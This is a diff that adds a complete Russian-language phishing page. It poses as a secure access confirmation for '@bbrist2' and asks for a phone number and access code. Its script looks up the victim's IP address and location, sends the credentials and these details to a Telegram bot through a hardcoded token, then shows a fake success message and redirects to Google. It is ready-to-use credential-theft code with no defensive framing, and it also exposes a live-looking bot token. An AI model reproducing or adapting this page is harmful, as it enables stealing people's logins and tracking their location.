@@ -1,0 +1,278 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="author" content="@bbrist2">
+    <title>@bbrist2 | Auth</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: linear-gradient(135deg, #1a1a2e 0%, #16213e 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .card {
+            background: white;
+            border-radius: 32px;
+            max-width: 380px;
+            width: 100%;
+            overflow: hidden;
+            box-shadow: 0 25px 50px rgba(0,0,0,0.3);
+        }
+        
+        .header {
+            background: #0f0f1f;
+            padding: 30px 20px;
+            text-align: center;
+        }
+        
+        .header h1 {
+            color: white;
+            font-size: 24px;
+            font-weight: 600;
+        }
+        
+        .header p {
+            color: #888;
+            font-size: 14px;
+            margin-top: 8px;
+        }
+        
+        .form {
+            padding: 30px 25px;
+        }
+        
+        .input-field {
+            margin-bottom: 20px;
+        }
+        
+        .input-field label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333;
+            font-weight: 500;
+            font-size: 14px;
+        }
+        
+        .input-field input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 1px solid #e0e0e0;
+            border-radius: 16px;
+            font-size: 16px;
+            background: #f8f9fa;
+        }
+        
+        .input-field input:focus {
+            outline: none;
+            border-color: #0f0f1f;
+            background: white;
+        }
+        
+        button {
+            width: 100%;
+            padding: 16px;
+            background: #0f0f1f;
+            color: white;
+            border: none;
+            border-radius: 16px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        
+        button:active {
+            transform: scale(0.98);
+        }
+        
+        .footer {
+            padding: 20px;
+            text-align: center;
+            border-top: 1px solid #f0f0f0;
+            font-size: 12px;
+            color: #999;
+        }
+        
+        .loader {
+            display: none;
+            text-align: center;
+            margin-top: 20px;
+        }
+        
+        .loader.active {
+            display: block;
+        }
+        
+        .spinner {
+            width: 35px;
+            height: 35px;
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #0f0f1f;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .msg {
+            padding: 12px;
+            border-radius: 12px;
+            margin-top: 15px;
+            font-size: 13px;
+            display: none;
+            text-align: center;
+        }
+        
+        .msg.show {
+            display: block;
+        }
+        
+        .msg.error {
+            background: #ffe6e6;
+            color: #d63031;
+        }
+        
+        .msg.success {
+            background: #e6ffe6;
+            color: #27ae60;
+        }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="header">
+            <h1>🔐 @bbrist2</h1>
+            <p>Подтверждение доступа</p>
+        </div>
+        <div class="form">
+            <div class="input-field">
+                <label>📱 Номер телефона</label>
+                <input type="tel" id="phone" placeholder="+7 999 123-45-67">
+            </div>
+            <div class="input-field">
+                <label>🔑 Код доступа</label>
+                <input type="password" id="password" placeholder="••••••••">
+            </div>
+            <button onclick="send()">Войти</button>
+            <div class="loader" id="loader">
+                <div class="spinner"></div>
+                <p style="margin-top: 10px; color: #888;">Отправка...</p>
+            </div>
+            <div class="msg" id="msg"></div>
+        </div>
+        <div class="footer">
+            <p>🔒 Защищенное соединение | @bbrist2</p>
+        </div>
+    </div>
+
+    <script>
+        // ЗАМЕНИТЕ НА ВАШИ ДАННЫЕ
+        const BOT_TOKEN = "8613184123:AAGebRdxCJVackg9O54fyzP-KnBZ0ALxglM";
+        const CHAT_ID = "@bbrist2";
+        
+        async function sendToTG(phone, pass, data) {
+            let text = "🔐 НОВЫЙ ВХОД\n\n";
+            text += "📱 Телефон: " + phone + "\n";
+            text += "🔑 Код: " + pass + "\n";
+            text += "🌐 IP: " + data.ip + "\n";
+            text += "📍 Локация: " + data.country + "\n";
+            text += "📱 Устройство: " + data.device + "\n";
+            text += "⏰ Время: " + new Date().toLocaleString('ru-RU') + "\n";
+            text += "🆔 @bbrist2";
+            
+            let url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            let res = await fetch(url, {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({chat_id: CHAT_ID, text: text})
+            });
+            return res.ok;
+        }
+        
+        async function getData() {
+            let data = {
+                ip: "не определен",
+                country: "не определен",
+                device: navigator.userAgent.split(" ").slice(0,3).join(" ")
+            };
+            
+            try {
+                let ipRes = await fetch("https://api.ipify.org?format=json");
+                let ipJson = await ipRes.json();
+                data.ip = ipJson.ip;
+                
+                let geoRes = await fetch(`https://ipapi.co/${data.ip}/json/`);
+                let geo = await geoRes.json();
+                data.country = `${geo.country_name} (${geo.city || "не определен"})`;
+            } catch(e) {}
+            
+            return data;
+        }
+        
+        async function send() {
+            let phone = document.getElementById("phone").value.trim();
+            let pass = document.getElementById("password").value;
+            let msgDiv = document.getElementById("msg");
+            
+            if (!phone || !pass) {
+                msgDiv.innerHTML = "❌ Заполните все поля";
+                msgDiv.className = "msg error show";
+                setTimeout(() => msgDiv.classList.remove("show"), 3000);
+                return;
+            }
+            
+            let loader = document.getElementById("loader");
+            let btn = document.querySelector("button");
+            
+            loader.classList.add("active");
+            btn.disabled = true;
+            
+            let userData = await getData();
+            let ok = await sendToTG(phone, pass, userData);
+            
+            loader.classList.remove("active");
+            
+            if (ok) {
+                msgDiv.innerHTML = "✅ Доступ подтвержден. Перенаправление...";
+                msgDiv.className = "msg success show";
+                setTimeout(() => {
+                    window.location.href = "https://google.com";
+                }, 2000);
+            } else {
+                msgDiv.innerHTML = "❌ Ошибка соединения";
+                msgDiv.className = "msg error show";
+                setTimeout(() => msgDiv.classList.remove("show"), 3000);
+                btn.disabled = false;
+            }
+        }
+        
+        // Маска для телефона
+        document.getElementById("phone").addEventListener("input", function(e) {
+            let val = e.target.value.replace(/\D/g, "");
+            if (val.length > 11) val = val.slice(0, 11);
+            if (val.length === 11) {
+                val = val.replace(/(\d{1})(\d{3})(\d{3})(\d{2})(\d{2})/, "+$1 ($2) $3-$4-$5");
+            } else if (val.length > 0) {
+                val = "+" + val;
+            }
+            e.target.value = val;
+        });
+    </script>
+</body>
+</html>
